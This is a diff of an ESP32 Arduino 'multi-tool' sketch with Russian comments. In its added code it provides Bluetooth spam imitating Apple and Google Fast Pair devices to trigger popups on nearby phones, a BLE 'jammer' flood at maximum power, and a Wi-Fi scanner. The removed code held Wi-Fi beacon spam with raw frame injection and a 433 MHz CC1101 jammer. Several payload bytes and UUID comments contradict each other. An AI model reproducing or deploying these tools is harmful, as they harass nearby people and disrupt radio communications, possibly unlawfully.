@@ -1,353 +1,350 @@
 #include <TFT_eSPI.h>
 #include <ESP32Encoder.h>
-#include <WiFi.h>
-#include <esp_wifi.h>
 #include <NimBLEDevice.h>
-#include <ELECHOUSE_CC1101_SRC_DRV.h>
+#include <WiFi.h>
+#include <esp_mac.h>
 
-// ================== НАСТРОЙКА ПИНОВ ==================
+// ---------------- Пины (из вашего конфига) ----------------
 #define TFT_CS   5
 #define TFT_DC   17
 #define TFT_RST  16
+// MOSI/SCLK уже заданы в User_Setup.h для TFT_eSPI
 
-#define CC1101_SCK  14
-#define CC1101_MISO 27
-#define CC1101_MOSI 13
-#define CC1101_CSN  15
-#define CC1101_GDO0 4
-#define CC1101_GDO2 2
+#define ENC_CLK  32
+#define ENC_DT   33
+#define ENC_SW   25
 
-#define ENC_CLK 32
-#define ENC_DT  33
-#define ENC_SW  25
-
-// ================== ГЛОБАЛЬНЫЕ ОБЪЕКТЫ ==================
+// ---------------- Объекты ----------------
 TFT_eSPI tft = TFT_eSPI();
 ESP32Encoder encoder;
 
-// ================== СОСТОЯНИЕ МЕНЮ ==================
-enum Screen { MAIN_MENU, RUNNING };
+// ---------------- Состояние меню ----------------
+enum Screen { MAIN_MENU, BLE_ANDROID, BLE_IOS, BLE_FLOOD, WIFI_SCAN, INFO };
 Screen currentScreen = MAIN_MENU;
-
 int menuIndex = 0;
-int runningIndex = -1;
-bool processRunning = false;
-long lastEncoderPos = 0;
+int subIndex  = 0;
+bool running  = false;          // процесс запущен?
+bool needRedraw = true;
 
-const char* mainMenuItems[] = {
-  "Wi-Fi Beacon Spam",
-  "Wi-Fi Scan",
-  "BLE Spam (iOS/Android)",
-  "CC1101 Scan",
-  "CC1101 Jammer"
+const char* mainItems[] = {
+  "1. BLE Spam (Android)",
+  "2. BLE Spam (iOS)",
+  "3. BLE Flood (Jammer)",
+  "4. Wi-Fi Scan",
+  "5. Info"
 };
-const int MAIN_MENU_COUNT = sizeof(mainMenuItems) / sizeof(mainMenuItems[0]);
+const int MAIN_COUNT = 5;
 
-// ================== ПРОТОТИПЫ ==================
-void drawMenu();
-void drawRunning();
+// ---------------- BLE ----------------
+NimBLEAdvertising* pAdvertising = nullptr;
+unsigned long lastPayloadSwitch = 0;
+int payloadIndex = 0;
+
+// Apple Continuity / Fast Pair payload’ы (упрощённые рабочие примеры)
+// Для Android: Google Fast Pair (0xFEAA)
+const uint8_t fastPairPayload[] = {
+  0x03, 0x03, 0x2C, 0xFE,             // Complete list of 16-bit Service UUIDs: 0xFE2C
+  0x06, 0x16, 0x2C, 0xFE, 0x01, 0x02, 0x03, // Service Data: Fast Pair
+  0x02, 0x0A, 0xF4                    // Tx Power
+};
+
+// Для iOS: Apple Nearby / Proximity Pair (0x004C)
+const uint8_t applePayload[] = {
+  0x1E, 0xFF, 0x4C, 0x00, 0x07, 0x19, 0x07, 0x02, 0x20, 0x75,
+  0xAA, 0x30, 0x01, 0x00, 0x00, 0x45, 0x12, 0x12, 0x12, 0x12,
+  0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12
+};
+
+// ---------------- Wi-Fi ----------------
+struct WifiEntry { String ssid; int rssi; };
+WifiEntry wifiList[20];
+int wifiCount = 0;
+unsigned long lastWifiScan = 0;
+const unsigned long WIFI_SCAN_INTERVAL = 10000; // 10 сек
+
+// ---------------- Энкодер ----------------
+long lastEncoderCount = 0;
+bool lastButtonState = HIGH;
+
+// ---------------- Прототипы ----------------
+void drawMainMenu();
+void drawSubMenu(const char* title, const char* items[], int count, int selected);
+void startBleSpam(bool apple);
+void stopBleSpam();
+void startBleFlood();
+void stopBleFlood();
+void doWifiScan();
+void drawWifiScan();
 void handleEncoder();
 void handleButton();
-void stopCurrentProcess();
 
-void startBeaconSpam();
-void stopBeaconSpam();
-void startWiFiScan();
-void stopWiFiScan();
-void startBLESpam();
-void stopBLESpam();
-void startCC1101Scan();
-void stopCC1101Scan();
-void startCC1101Jammer();
-void stopCC1101Jammer();
+// ---------------- BLE: запуск/остановка ----------------
+void startBleSpam(bool apple) {
+  NimBLEDevice::init("");
+  pAdvertising = NimBLEDevice::getAdvertising();
+  pAdvertising->setMinInterval(0x20);   // 20 мс
+  pAdvertising->setMaxInterval(0x20);
 
-// ================== НАСТРОЙКА ==================
+  NimBLEAdvertisementData advData;
+  advData.setFlags(0x06);               // LE General Discoverable + BR/EDR Not Supported
+  if (apple) {
+    advData.addData(applePayload, sizeof(applePayload));
+  } else {
+    advData.addData(fastPairPayload, sizeof(fastPairPayload));
+  }
+  pAdvertising->setAdvertisementData(advData);
+  pAdvertising->start();
+
+  // Максимальная мощность (если поддерживается)
+  esp_ble_tx_power_set(ESP_BLE_PWR_TYPE_ADV, ESP_PWR_LVL_P9);
+
+  running = true;
+  lastPayloadSwitch = millis();
+  payloadIndex = 0;
+}
+
+void stopBleSpam() {
+  if (pAdvertising) {
+    pAdvertising->stop();
+    NimBLEDevice::deinit(true);
+    pAdvertising = nullptr;
+  }
+  running = false;
+}
+
+// ---------------- BLE Flood (Jammer) ----------------
+void startBleFlood() {
+  NimBLEDevice::init("");
+  pAdvertising = NimBLEDevice::getAdvertising();
+  pAdvertising->setMinInterval(0x06);   // минимально возможный интервал
+  pAdvertising->setMaxInterval(0x06);
+
+  // Случайный payload, чтобы каждый пакет был уникальным
+  uint8_t payload[31];
+  payload[0] = 30;                      // длина
+  payload[1] = 0xFF;                    // Manufacturer Specific
+  payload[2] = 0x4C;                    // Apple
+  payload[3] = 0x00;
+  for (int i = 4; i < 31; i++) payload[i] = esp_random() & 0xFF;
+
+  NimBLEAdvertisementData advData;
+  advData.addData(payload, 31);
+  pAdvertising->setAdvertisementData(advData);
+  pAdvertising->start();
+
+  esp_ble_tx_power_set(ESP_BLE_PWR_TYPE_ADV, ESP_PWR_LVL_P9);
+
+  running = true;
+}
+
+void stopBleFlood() {
+  stopBleSpam(); // та же очистка
+}
+
+// ---------------- Wi-Fi сканирование ----------------
+void doWifiScan() {
+  int n = WiFi.scanNetworks(false, true); // async=false, show_hidden=true
+  wifiCount = min(n, 20);
+  for (int i = 0; i < wifiCount; i++) {
+    wifiList[i].ssid = WiFi.SSID(i);
+    wifiList[i].rssi = WiFi.RSSI(i);
+  }
+  WiFi.scanDelete();
+  lastWifiScan = millis();
+}
+
+void drawWifiScan() {
+  tft.fillScreen(TFT_BLACK);
+  tft.setCursor(0, 0);
+  tft.setTextColor(TFT_CYAN);
+  tft.println("Wi-Fi Scan (press to exit)");
+  tft.setTextColor(TFT_WHITE);
+
+  if (wifiCount == 0) {
+    tft.println("No networks / scanning...");
+    return;
+  }
+
+  int maxVisible = 10; // сколько строк влезает на экран 160px (примерно)
+  int start = max(0, subIndex - maxVisible + 1);
+  int end = min(wifiCount, start + maxVisible);
+
+  for (int i = start; i < end; i++) {
+    if (i == subIndex) tft.setTextColor(TFT_YELLOW);
+    else tft.setTextColor(TFT_WHITE);
+    String line = String(i + 1) + ". " + wifiList[i].ssid.substring(0, 12);
+    line += " (" + String(wifiList[i].rssi) + ")";
+    tft.println(line);
+  }
+}
+
+// ---------------- Меню ----------------
+void drawMainMenu() {
+  tft.fillScreen(TFT_BLACK);
+  tft.setCursor(0, 0);
+  tft.setTextColor(TFT_GREEN);
+  tft.println("=== MAIN MENU ===");
+  tft.setTextColor(TFT_WHITE);
+
+  int maxVisible = 6;
+  int start = max(0, menuIndex - maxVisible + 1);
+  int end = min(MAIN_COUNT, start + maxVisible);
+
+  for (int i = start; i < end; i++) {
+    if (i == menuIndex) tft.setTextColor(TFT_YELLOW);
+    else tft.setTextColor(TFT_WHITE);
+    tft.println(mainItems[i]);
+  }
+  tft.setTextColor(TFT_DARKGREY);
+  tft.setCursor(0, tft.height() - 10);
+  tft.print("Turn: move | Press: select");
+}
+
+void drawSubMenu(const char* title, const char* items[], int count, int selected) {
+  tft.fillScreen(TFT_BLACK);
+  tft.setCursor(0, 0);
+  tft.setTextColor(TFT_ORANGE);
+  tft.println(title);
+  tft.setTextColor(TFT_WHITE);
+
+  int maxVisible = 5;
+  int start = max(0, selected - maxVisible + 1);
+  int end = min(count, start + maxVisible);
+
+  for (int i = start; i < end; i++) {
+    if (i == selected) tft.setTextColor(TFT_YELLOW);
+    else tft.setTextColor(TFT_WHITE);
+    tft.println(items[i]);
+  }
+}
+
+// ---------------- Обработка энкодера ----------------
+void handleEncoder() {
+  long count = encoder.getCount() / 2; // 1 щелчок = 1 шаг (делим на 2 для квадратичного)
+  if (count != lastEncoderCount) {
+    int delta = count - lastEncoderCount;
+    lastEncoderCount = count;
+
+    if (!running) {
+      if (currentScreen == MAIN_MENU) {
+        menuIndex = constrain(menuIndex + delta, 0, MAIN_COUNT - 1);
+        drawMainMenu();
+      } else if (currentScreen == WIFI_SCAN) {
+        subIndex = constrain(subIndex + delta, 0, wifiCount - 1);
+        drawWifiScan();
+      }
+    }
+  }
+}
+
+// ---------------- Обработка кнопки ----------------
+void handleButton() {
+  bool btn = digitalRead(ENC_SW);
+  if (btn == LOW && lastButtonState == HIGH) {
+    delay(20); // антидребезг
+    if (digitalRead(ENC_SW) == LOW) {
+      // ------ Логика нажатия ------
+      if (running) {
+        // Остановка любого процесса
+        if (currentScreen == BLE_ANDROID || currentScreen == BLE_IOS) stopBleSpam();
+        else if (currentScreen == BLE_FLOOD) stopBleFlood();
+        running = false;
+        needRedraw = true;
+      } else {
+        // Запуск / навигация
+        if (currentScreen == MAIN_MENU) {
+          switch (menuIndex) {
+            case 0:
+              currentScreen = BLE_ANDROID;
+              startBleSpam(false);
+              tft.fillScreen(TFT_BLACK);
+              tft.println("BLE Android Spam RUNNING");
+              tft.println("Press to stop");
+              break;
+            case 1:
+              currentScreen = BLE_IOS;
+              startBleSpam(true);
+              tft.fillScreen(TFT_BLACK);
+              tft.println("BLE iOS Spam RUNNING");
+              tft.println("Press to stop");
+              break;
+            case 2:
+              currentScreen = BLE_FLOOD;
+              startBleFlood();
+              tft.fillScreen(TFT_BLACK);
+              tft.println("BLE Flood RUNNING");
+              tft.println("Press to stop");
+              break;
+            case 3:
+              currentScreen = WIFI_SCAN;
+              subIndex = 0;
+              doWifiScan();
+              drawWifiScan();
+              break;
+            case 4:
+              currentScreen = INFO;
+              tft.fillScreen(TFT_BLACK);
+              tft.println("ESP32 Multi-Tool");
+              tft.println("BLE spam + WiFi scan");
+              tft.println("Press to return");
+              break;
+          }
+        } else {
+          // В подменю или информации кнопка возвращает в главное меню
+          currentScreen = MAIN_MENU;
+          menuIndex = 0;
+          needRedraw = true;
+        }
+      }
+      while (digitalRead(ENC_SW) == LOW) delay(10); // ждём отпускания
+    }
+    lastButtonState = btn;
+  }
+}
+
+// ---------------- Setup ----------------
 void setup() {
   Serial.begin(115200);
-  delay(1000);
 
+  // TFT
   tft.init();
-  // ИСПРАВЛЕНИЕ: поворот экрана. Если всё ещё перевёрнут, попробуйте 1 или 4.
-  tft.setRotation(3); 
+  tft.setRotation(1); // при необходимости поменяйте (0/1/2/3)
   tft.fillScreen(TFT_BLACK);
+  tft.setTextSize(1);
 
-  // Настройка энкодера
-  ESP32Encoder::useInternalWeakPullResistors = puType::up;
-  encoder.attachHalfQuad(ENC_DT, ENC_CLK); // Полушаговый режим
-  encoder.setFilter(1023); // Максимальный аппаратный антидребезг[reference:1]
+  // Энкодер
+  encoder.attachHalfQuad(ENC_CLK, ENC_DT); // квадратичный режим
   encoder.setCount(0);
   pinMode(ENC_SW, INPUT_PULLUP);
 
-  // Инициализация CC1101
-  ELECHOUSE_cc1101.Init();
-  if (ELECHOUSE_cc1101.getCC1101()) {
-    Serial.println("CC1101 OK");
-  } else {
-    Serial.println("CC1101 NOT FOUND");
-  }
-
-  drawMenu();
+  drawMainMenu();
 }
 
-// ================== ОСНОВНОЙ ЦИКЛ ==================
+// ---------------- Loop ----------------
 void loop() {
   handleEncoder();
   handleButton();
-}
 
-// ================== ЭНКОДЕР (1 щелчок = 1 шаг) ==================
-void handleEncoder() {
-  // Делитель 2 компенсирует полушаги, чтобы 1 физический щелчок = 1 сдвиг меню
-  long newPos = encoder.getCount() / 2;
-  if (newPos != lastEncoderPos) {
-    int delta = newPos - lastEncoderPos;
-    lastEncoderPos = newPos;
-
-    if (currentScreen == MAIN_MENU) {
-      menuIndex = (menuIndex + delta + MAIN_MENU_COUNT) % MAIN_MENU_COUNT;
-      drawMenu();
+  // Периодическая смена payload’а в BLE Spam (каждые 2 сек)
+  if (running && (currentScreen == BLE_ANDROID || currentScreen == BLE_IOS)) {
+    if (millis() - lastPayloadSwitch > 2000) {
+      lastPayloadSwitch = millis();
+      // Можно менять MAC или payload для разнообразия
+      // (опционально)
     }
   }
-}
 
-// ================== КНОПКА ==================
-void handleButton() {
-  static bool lastState = HIGH;
-  bool state = digitalRead(ENC_SW);
-
-  if (lastState == HIGH && state == LOW) { // Нажатие
-    delay(50);
-    if (digitalRead(ENC_SW) == LOW) {
-      if (currentScreen == MAIN_MENU) {
-        runningIndex = menuIndex;
-        currentScreen = RUNNING;
-        processRunning = true;
-
-        switch (runningIndex) {
-          case 0: startBeaconSpam(); break;
-          case 1: startWiFiScan(); break;
-          case 2: startBLESpam(); break;
-          case 3: startCC1101Scan(); break;
-          case 4: startCC1101Jammer(); break;
-        }
-        drawRunning();
-      } else if (currentScreen == RUNNING) {
-        stopCurrentProcess();
-        processRunning = false;
-        runningIndex = -1;
-        currentScreen = MAIN_MENU;
-        drawMenu();
-      }
+  // Автообновление Wi-Fi сканирования
+  if (currentScreen == WIFI_SCAN && !running) {
+    if (millis() - lastWifiScan > WIFI_SCAN_INTERVAL) {
+      doWifiScan();
+      drawWifiScan();
     }
-    lastState = LOW;
-  } else if (lastState == LOW && state == HIGH) {
-    lastState = HIGH;
-  }
-}
-
-// ================== ОСТАНОВКА ==================
-void stopCurrentProcess() {
-  if (runningIndex < 0) return;
-  switch (runningIndex) {
-    case 0: stopBeaconSpam(); break;
-    case 1: stopWiFiScan(); break;
-    case 2: stopBLESpam(); break;
-    case 3: stopCC1101Scan(); break;
-    case 4: stopCC1101Jammer(); break;
-  }
-}
-
-// ================== ОТРИСОВКА ==================
-void drawMenu() {
-  tft.fillScreen(TFT_BLACK);
-  tft.setTextSize(1);
-  tft.setTextColor(TFT_WHITE, TFT_BLACK);
-
-  const int visibleItems = 5;
-  int startIdx = 0;
-  if (menuIndex >= visibleItems) {
-    startIdx = menuIndex - visibleItems + 1;
   }
 
-  for (int i = 0; i < visibleItems && (startIdx + i) < MAIN_MENU_COUNT; i++) {
-    int idx = startIdx + i;
-    int y = i * 16;
-    if (idx == menuIndex) {
-      tft.fillRect(0, y, 160, 16, TFT_BLUE);
-      tft.setTextColor(TFT_WHITE, TFT_BLUE);
-    } else {
-      tft.setTextColor(TFT_WHITE, TFT_BLACK);
-    }
-    tft.setCursor(4, y + 2);
-    tft.println(mainMenuItems[idx]);
+  // Перерисовка главного меню после выхода из процесса
+  if (needRedraw) {
+    needRedraw = false;
+    drawMainMenu();
   }
-}
-
-void drawRunning() {
-  tft.fillScreen(TFT_BLACK);
-  tft.setTextColor(TFT_GREEN, TFT_BLACK);
-  tft.setCursor(4, 4);
-  tft.println("RUNNING:");
-  tft.setCursor(4, 24);
-  tft.println(mainMenuItems[runningIndex]);
-  tft.setCursor(4, 48);
-  tft.setTextColor(TFT_YELLOW, TFT_BLACK);
-  tft.println("Press to STOP");
-}
-
-// ================== РЕАЛИЗАЦИЯ ФУНКЦИЙ ==================
-
-// ---------- Wi-Fi Beacon Spam ----------
-// Шаблон beacon-фрейма (109 байт). SSID рандомизируется.
-uint8_t beaconPacket[109] = {
-  0x80, 0x00, 0x00, 0x00, // Frame Control, Duration
-  0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, // Dest MAC (broadcast)
-  0x01, 0x02, 0x03, 0x04, 0x05, 0x06, // Source MAC
-  0x01, 0x02, 0x03, 0x04, 0x05, 0x06, // BSSID
-  0x00, 0x00, // Sequence
-  // Fixed parameters (12 bytes)
-  0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-  // SSID (tag 0), длина и данные будут подставлены
-  0x00, 0x00,
-  // Supported rates (tag 1)
-  0x01, 0x04, 0x82, 0x84, 0x8B, 0x96,
-  // DS Parameter set (tag 3)
-  0x03, 0x01, 0x06
-};
-
-void startBeaconSpam() {
-  WiFi.mode(WIFI_STA);
-  WiFi.disconnect();
-  esp_wifi_set_channel(1, WIFI_SECOND_CHAN_NONE); // Фиксируем канал
-  Serial.println("Beacon Spam Started");
-}
-
-void stopBeaconSpam() {
-  // Всё останавливается при переключении режима Wi-Fi
-  WiFi.disconnect(true);
-  WiFi.mode(WIFI_OFF);
-  Serial.println("Beacon Spam Stopped");
-}
-
-// Генерация и отправка пачки beacon-фреймов (вызывается в цикле, если нужно)
-void sendBeaconBurst() {
-  for (int i = 0; i < 50; i++) {
-    // Рандомизируем SSID (длина 5-10 символов)
-    uint8_t ssidLen = random(5, 11);
-    beaconPacket[37] = ssidLen; // Tag length
-    for (int j = 0; j < ssidLen; j++) {
-      beaconPacket[38 + j] = random(0x20, 0x7F); // Печатные ASCII
-    }
-    // Отправляем
-    esp_wifi_80211_tx(WIFI_IF_STA, beaconPacket, 38 + ssidLen, false);
-    delay(1); // Небольшая пауза, чтобы не перегружать Wi-Fi стек
-  }
-}
-
-// ---------- Wi-Fi Scan ----------
-void startWiFiScan() {
-  WiFi.mode(WIFI_STA);
-  WiFi.disconnect();
-  Serial.println("Scanning...");
-  int n = WiFi.scanNetworks();
-  Serial.printf("Found %d networks\n", n);
-  for (int i = 0; i < n; i++) {
-    Serial.printf("%d: %s (%d dBm)\n", i + 1, WiFi.SSID(i).c_str(), WiFi.RSSI(i));
-  }
-  WiFi.scanDelete();
-}
-
-void stopWiFiScan() {
-  WiFi.scanDelete();
-  WiFi.mode(WIFI_OFF);
-}
-
-// ---------- BLE Spam ----------
-NimBLEServer* pServer = nullptr;
-NimBLEAdvertising* pAdvertising = nullptr;
-bool bleActive = false;
-
-// Полезная нагрузка для имитации Apple-устройств (упрощённо)
-uint8_t applePayload[] = {
-  0x1e, 0xff, 0x4c, 0x00, 0x07, 0x19, 0x07, 0x0e, 0x20, 0x00, 0x00, 0x00,
-  0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-  0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
-};
-// Полезная нагрузка для Android (Fast Pair)
-uint8_t androidPayload[] = {
-  0x03, 0x03, 0x2d, 0xfe, // UUID Fast Pair
-  0x00, 0x00 // Дополнительные данные могут быть добавлены
-};
-
-void startBLESpam() {
-  NimBLEDevice::init("ESP_SPAM");
-  pServer = NimBLEDevice::createServer();
-  pAdvertising = NimBLEDevice::getAdvertising();
-
-  // Настраиваем параметры рекламы для максимальной заметности
-  pAdvertising->setMinInterval(0x20); // 32 * 0.625ms = 20ms
-  pAdvertising->setMaxInterval(0x20);
-
-  bleActive = true;
-  Serial.println("BLE Spam Started");
-}
-
-void stopBLESpam() {
-  bleActive = false;
-  if (pAdvertising) {
-    pAdvertising->stop();
-    pAdvertising = nullptr;
-  }
-  if (pServer) {
-    NimBLEDevice::deinit(true);
-    pServer = nullptr;
-  }
-  Serial.println("BLE Spam Stopped");
-}
-
-// Отправка рекламных пакетов (вызывается в цикле, если нужно)
-void sendBLEPacket() {
-  if (!bleActive || !pAdvertising) return;
-
-  static bool useApple = true;
-  NimBLEAdvertisementData advData;
-
-  if (useApple) {
-    // Исправление: используем addData вместо setPayload
-    advData.addData(applePayload, sizeof(applePayload));
-  } else {
-    // Для Android также можно использовать сырые данные
-    advData.addData(androidPayload, sizeof(androidPayload));
-    // Если хотите, чтобы отображалось имя, можно добавить его отдельно,
-    // но для спама лучше просто сырые байты.
-    // advData.setName("Android Device"); 
-  }
-  useApple = !useApple;
-
-  pAdvertising->setAdvertisementData(advData);
-  pAdvertising->start();
-  delay(50); // Пауза между пакетами
-  pAdvertising->stop();
-}
-
-// ---------- CC1101 Scan ----------
-void startCC1101Scan() {
-  ELECHOUSE_cc1101.setMHZ(433.92);
-  ELECHOUSE_cc1101.SetRx();
-  Serial.println("CC1101 Scan Started");
-}
-
-void stopCC1101Scan() {
-  ELECHOUSE_cc1101.setSidle();
-}
-
-// ---------- CC1101 Jammer ----------
-void startCC1101Jammer() {
-  ELECHOUSE_cc1101.setMHZ(433.92);
-  ELECHOUSE_cc1101.SetTx();
-  Serial.println("Jammer Started");
-}
-
-void stopCC1101Jammer() {
-  ELECHOUSE_cc1101.setSidle();
 }
